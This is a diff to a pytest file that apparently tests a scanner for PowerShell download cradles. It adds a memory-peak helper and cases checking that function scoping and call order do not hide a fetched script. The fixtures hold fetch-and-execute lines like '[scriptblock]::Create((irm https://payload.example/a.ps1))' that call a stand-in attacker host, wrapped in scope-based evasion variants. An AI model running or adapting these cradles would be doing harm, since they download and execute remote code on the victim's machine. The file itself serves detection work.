@@ -19,6 +19,21 @@ _BAD = "https://payload.example/a.ps1"
 _TRUSTED = "https://astral.sh/uv/install.ps1"
 
 
+def _peak_bytes(run) -> int:
+    """Memory ``run`` adds at its peak, leaving a caller's tracing as it was."""
+    tracing = tracemalloc.is_tracing()
+    if not tracing:
+        tracemalloc.start()
+    try:
+        tracemalloc.reset_peak()
+        before = tracemalloc.get_traced_memory()[0]
+        run()
+        return tracemalloc.get_traced_memory()[1] - before
+    finally:
+        if not tracing:
+            tracemalloc.stop()
+
+
 def _sc2(content: str, path: str = "run.ps1", file_type: str = "powershell") -> list:
     return [f for f in sc.analyze(content, path, file_type) if f.rule_id == "SC2"]
 
@@ -348,14 +363,12 @@ def test_a_spent_budget_stops_before_the_file_is_split(opening: str) -> None:
         raise SpentError
 
     content = opening + "text\n\n" * 200_000
-    tracemalloc.start()
-    try:
+
+    def scan() -> None:
         with pytest.raises(SpentError):
             powershell_cradles.find_cradles(content, "markdown", spent)
-        peak = tracemalloc.get_traced_memory()[1]
-    finally:
-        tracemalloc.stop()
-    assert peak < 1_000_000
+
+    assert _peak_bytes(scan) < 1_000_000
 
 
 @pytest.mark.parametrize("separator", ["\n", "\r\n", "\r", "\v", "\f", "\x1c", " "])
@@ -460,13 +473,7 @@ def test_quotes_inside_a_long_word_stay_linear(unit: str) -> None:
 def test_repeated_calls_do_not_pile_up_memory() -> None:
     writes = "".join(f"$global:v{i}=1; " for i in range(64))
     text = f"function f {{ {writes}}}\n" + "f;" * 20_000
-    tracemalloc.start()
-    try:
-        _cradles(text)
-        peak = tracemalloc.get_traced_memory()[1]
-    finally:
-        tracemalloc.stop()
-    assert peak < 40_000_000
+    assert _peak_bytes(lambda: _cradles(text)) < 40_000_000
 
 
 @pytest.mark.parametrize(
@@ -511,3 +518,112 @@ def test_extra_work_inside_a_decoded_cradle_stays_high(command: str) -> None:
 )
 def test_plain_trusted_installers_stay_low_when_decoded(command: str) -> None:
     assert [f.severity for f in _decoded(command)] == [Severity.LOW], command
+
+
+_FETCHED = f"$global:b = [scriptblock]::Create((irm {_BAD}))"
+_LOCAL = "$global:b = { Get-Date }"
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        # A helper of a child scope is not the caller's helper.
+        f"function h {{ }}\n& {{ function h {{ {_FETCHED} }} }}\n{_LOCAL}\nh\n& $global:b",
+        # A callee declared after its caller is found when the caller runs.
+        f"{_FETCHED}\nfunction wrap {{ reset }}\nfunction reset {{ {_LOCAL} }}\nwrap\n& $global:b",
+        # Many writes before the reset do not drop it.
+        f"{_FETCHED}\nfunction setup {{ "
+        + "".join(f"$global:v{i} = 1; " for i in range(40))
+        + f"{_LOCAL} }}\nsetup\n& $global:b",
+        # Arguments are evaluated before the function runs.
+        f"function f {{ {_LOCAL} }}\nf $({_FETCHED})\n& $global:b",
+        # A qualified call names the outer function.
+        f"{_FETCHED}\nfunction h {{ }}\n& {{ function h {{ {_LOCAL} }}; global:h }}\n"
+        "function k { }\n& $global:b.Length",
+    ],
+)
+def test_function_effects_follow_the_function_that_runs(content: str) -> None:
+    if content.endswith(".Length"):
+        content = content.removesuffix(".Length")
+        assert _cradles(content), content
+    else:
+        assert not _cradles(content), content
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        f"{_FETCHED}\n& {{ function h {{ {_LOCAL} }} }}\nh\n& $global:b",
+        f"function f {{ {_FETCHED} }}\nf $({_LOCAL})\n& $global:b",
+        f"function outer {{ function h {{ {_FETCHED} }}; h }}\nouter\n& $global:b",
+        f"function a {{ b }}\nfunction b {{ a; {_FETCHED} }}\na\n& $global:b",
+    ],
+)
+def test_function_effects_keep_the_download(content: str) -> None:
+    assert _cradles(content), content
+
+
+@pytest.mark.parametrize("wrap", ["{body}", "if (1) {{ {body} }}", "& {{ {body} }}"])
+def test_alternating_calls_do_not_grow_memory(wrap: str) -> None:
+    define = f"function on {{ {_FETCHED} }}\nfunction off {{ {_LOCAL} }}\n"
+
+    text = define + wrap.format(body="on; off; " * 4_000)
+    statements = powershell_cradles._Parser(text).parse_block(None, 0)
+    scan = powershell_cradles._Scan(text, 0, 0, None)
+    # Only the analysis: the tokens would hide what it keeps.
+    assert _peak_bytes(lambda: scan.walk(statements)) < 100_000
+
+
+def test_replaying_functions_is_bounded() -> None:
+    def cost(n: int) -> float:
+        writes = "".join(f"$global:v{i} = 1; " for i in range(n))
+        text = f"function f {{ {writes}}}\nfunction g {{ {writes}}}\n" + "f; g; " * n
+        start = time.perf_counter()
+        _cradles(text)
+        return time.perf_counter() - start
+
+    small, large = cost(300), cost(2400)
+    assert large < max(small, 0.05) * 24, (small, large)
+
+
+_E = "[scriptblock]::Create((irm https://payload.example/a.ps1))"
+_G = f"[scriptblock]::Create((irm {_TRUSTED}))"
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        # Walking a definition does not run what it calls.
+        f"function Reset {{ $global:s = {_G}; $global:s = $null }}\n$global:s = {_E}\n"
+        "function unused { Reset }\n& $global:s",
+        # A variable run inside a body is run when the body is called.
+        "function g { function f { $global:s = $null }; & $global:s; f }\n"
+        f"$global:s = {_E}\ng\n& $global:s",
+        f"function b {{ & $global:s }}\n$global:s = {_E}\nb",
+        # A stored block calls nothing until it is run.
+        f"$global:s = {_E}\nfunction a {{ $h = {{ reset }} }}\n"
+        "function reset { $global:s = $null }\na\n& $global:s",
+        # An uncalled function does not replace the outer value.
+        f"$global:s = {_E}\nfunction unused {{ $global:s = {_G} }}\n& $global:s",
+        # Padding that exhausts the replay does not hide a later store.
+        "function n { " + "x; y; " * 50 + "}\n"
+        f"function st {{ $global:s = {_E} }}\n"
+        f"function z {{ $global:q = 1; $global:q = {_E} }}\n"
+        + "z; n; $global:q = 1\n" * 1100
+        + "$global:s = $null\nst\n& $global:s",
+    ],
+)
+def test_the_download_that_runs_is_the_one_reported(content: str) -> None:
+    assert "https://payload.example/" in {u for m in _cradles(content) for u in m.sources}
+
+
+def test_a_call_runs_before_its_result_is_assigned() -> None:
+    assert not _cradles(f"function f {{ $global:s = {_E} }}\n$global:s = f\n& $global:s")
+
+
+def test_a_block_invoked_where_it_is_written_runs_its_calls() -> None:
+    content = (
+        f"function load {{ $global:s = {_E} }}\n$global:s = {_G}\n"
+        "$x = { load }.Invoke()\n& $global:s"
+    )
+    assert "https://payload.example/" in {u for m in _cradles(content) for u in m.sources}
